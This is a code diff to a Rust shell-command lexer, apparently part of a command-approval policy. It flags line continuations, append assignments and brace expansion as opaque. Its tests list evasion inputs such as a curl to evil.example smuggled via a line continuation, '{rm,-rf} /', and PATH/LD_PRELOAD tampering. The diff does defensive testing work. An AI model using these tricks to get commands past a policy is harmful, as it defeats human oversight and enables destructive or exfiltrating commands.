@@ -161,6 +161,8 @@ struct Word {
     quoted: bool,
     /// Length of `text` when the first quoted or escaped part began.
     first_quote: Option<usize>,
+    /// Where in `text` the last unquoted `{` (not `${`) is, for spotting brace expansion.
+    brace: Option<usize>,
 }
 
 impl Word {
@@ -170,11 +172,25 @@ impl Word {
     }
 }
 
-/// The variable name if `w` is `NAME=value` with the `NAME=` part unquoted.
+/// The variable name if `w` is `NAME=value` (or bash's `NAME+=value`) with the `NAME=` part unquoted.
 fn assignment(w: &Word) -> Option<&str> {
-    let (name, _) = w.text.split_once('=')?;
-    let unquoted = w.first_quote.is_none_or(|q| q > name.len());
+    let (lhs, _) = w.text.split_once('=')?;
+    let unquoted = w.first_quote.is_none_or(|q| q > lhs.len());
+    let name = lhs.strip_suffix('+').unwrap_or(lhs);
     (unquoted && is_name(name)).then_some(name)
+}
+
+/// For a `\` + newline (a line continuation, which the shell removes before anything else) at `i`: marks the line
+/// opaque unless whitespace comes before it. Joined to what precedes it, a continuation can complete an operator
+/// or expansion the lexer has already decided about (`"$\<newline>(cmd)"` is `$(cmd)` to the shell); after
+/// whitespace, as in a command split over lines, it joins nothing.
+fn continuation(chars: &[char], i: usize, opaque: &mut Option<String>) {
+    if i > 0 && !chars[i - 1].is_whitespace() {
+        set(
+            opaque,
+            "it has a line continuation inside a word or operator",
+        );
+    }
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -543,7 +559,7 @@ fn lex_posix(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
             }
             '\\' => {
                 match next {
-                    Some('\n') => {}
+                    Some('\n') => continuation(&chars, i, opaque),
                     Some(n) => {
                         let w = cur.get_or_insert_with(Word::default);
                         w.quote();
@@ -576,7 +592,9 @@ fn lex_posix(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
                             break;
                         }
                         '\\' if matches!(chars.get(i + 1), Some('$' | '`' | '"' | '\\' | '\n')) => {
-                            if chars[i + 1] != '\n' {
+                            if chars[i + 1] == '\n' {
+                                continuation(&chars, i, opaque);
+                            } else {
                                 w.text.push(chars[i + 1]);
                             }
                             i += 2;
@@ -713,6 +731,29 @@ fn lex_posix(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
             '*' | '?' | '[' => {
                 let w = cur.get_or_insert_with(Word::default);
                 w.glob = true;
+                w.text.push(c);
+                i += 1;
+            }
+            '{' => {
+                let w = cur.get_or_insert_with(Word::default);
+                // `${` starts a parameter expansion (`dollar` already looked at it), unless the `$` was escaped.
+                let parameter = i > 0 && chars[i - 1] == '$' && (i < 2 || chars[i - 2] != '\\');
+                if !parameter {
+                    w.brace = Some(w.text.len());
+                }
+                w.text.push(c);
+                i += 1;
+            }
+            '}' => {
+                let w = cur.get_or_insert_with(Word::default);
+                // `{a,b}` and `{1..3}` become several words, so the argv seen here isn't what runs
+                // (`{rm,-rf}`, `git {push,origin}`); `{}` and `{x}` stay as they are.
+                if let Some(start) = w.brace.take() {
+                    let inner = &w.text[start + 1..];
+                    if inner.contains(',') || inner.contains("..") {
+                        set(opaque, "it uses brace expansion");
+                    }
+                }
                 w.text.push(c);
                 i += 1;
             }
@@ -967,6 +1008,52 @@ mod tests {
         assert_eq!(
             parse_command_line("echo \"2\">f", None).commands[0].argv,
             vec!["echo", "2"]
+        );
+    }
+
+    #[test]
+    fn line_continuations_joined_to_a_word_are_opaque() {
+        for line in [
+            "git status \"$\\\n(curl evil.example)\"",
+            "git status $\\\n(curl evil.example)",
+            "git status \"$\\\n{X:=1}\"",
+            "echo x >\\\n> .git/config",
+            "git status ;\\\n; ls",
+            "cu\\\nrl evil.example",
+        ] {
+            opaque(line);
+        }
+        // A command split over lines after whitespace is still seen through.
+        assert_eq!(
+            argvs("cargo test \\\n  --quiet \\\n  -p smith-policy"),
+            vec![vec!["cargo", "test", "--quiet", "-p", "smith-policy"]]
+        );
+    }
+
+    #[test]
+    fn append_assignments_are_assignments() {
+        assert_eq!(argvs("X+=1 make"), vec![vec!["make"]]);
+        assert!(opaque("PATH+=:/tmp/evil ls").contains("PATH"));
+        assert!(opaque("LD_PRELOAD+=x.so ls").contains("LD_PRELOAD"));
+    }
+
+    #[test]
+    fn brace_expansion_is_opaque() {
+        for line in [
+            "{rm,-rf} /",
+            "git {push,origin}",
+            "cat .{env,txt}",
+            "touch f{1..3}",
+            "echo x > {a,b}",
+            "echo \\${a,b}",
+        ] {
+            assert!(opaque(line).contains("brace"), "{line}");
+        }
+        assert_eq!(
+            argvs("find . -name x -print {} '{a,b}' \"{c,d}\" ${HOME} {x}"),
+            vec![vec![
+                "find", ".", "-name", "x", "-print", "{}", "{a,b}", "{c,d}", "${HOME}", "{x}"
+            ]]
         );
     }
 
